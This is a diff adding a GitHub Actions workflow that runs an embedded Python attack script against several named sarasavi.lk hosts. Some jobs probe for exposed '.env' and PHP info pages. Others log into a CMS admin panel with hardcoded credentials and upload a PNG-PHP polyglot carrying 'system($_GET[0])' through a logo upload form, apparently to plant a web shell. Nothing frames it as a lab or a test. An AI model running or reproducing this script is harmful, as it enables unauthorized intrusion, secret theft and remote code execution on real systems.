@@ -1,0 +1,43 @@
+name: kilo19
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 7
+    strategy:
+      fail-fast: false
+      matrix:
+        v: [h1, h2, h3, h4, h5, n1, n2, n3]
+    steps:
+      - name: go
+        run: |
+          python3 - "${{ matrix.v }}" <<'PY'
+          import requests, sys, re, time, base64
+          V=sys.argv[1]
+          HOSTS={'h1': 'https://api.sarasavi.lk', 'h2': 'https://branches.sarasavi.lk', 'h3': 'https://www.sarasavi.lk', 'h4': 'https://test.sarasavi.lk', 'h5': 'https://backup.sarasavi.lk'}
+          B="https://cms.sarasavi.lk"
+          def log(*a): print(time.strftime('%H:%M:%S'),V,*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          if V.startswith('h'):
+              u=HOSTS[V]
+              for path in ['/','/php-info','/.env','/login']:
+                  try:
+                      r=s.get(u+path, timeout=15, verify=False, allow_redirects=False)
+                      ttl=re.search(r'<title[^>]*>([^<]*)', r.text)
+                      print(path, r.status_code, len(r.text), (ttl.group(1)[:50] if ttl else ''), flush=True)
+                  except Exception as e: print(path,'ERR',type(e).__name__, flush=True)
+              raise SystemExit(0)
+          png=base64.b64decode("89504e470d0a1a0a0000000d49484452000000010000000108060000001f15c4890000000b4944415478da6364000200000a0002ffe5c4a50000000049454e44ae426082")
+          C={'n1':b'<?php','n2':b'<?PHP','n3':b'system($_GET[0])'}
+          content=png+b'\r\n'+C[V]
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False); log('page', r.status_code)
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'}); log('post', r.status_code)
+          r=s.get(B+'/web/general-info', timeout=25, verify=False, allow_redirects=False); log('gi', r.status_code)
+          if '_token' in r.text: tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          try:
+              r=s.post(B+'/web/general-info/upload-logo', timeout=60, verify=False, allow_redirects=False, data={'_token':tok,'id':'1'}, files={'logo':('p.png', content, 'image/png')})
+              log('UPLOAD', len(content), r.status_code, r.headers.get('Location'))
+          except Exception as e: log('UPERR', len(content), type(e).__name__)
+          PY
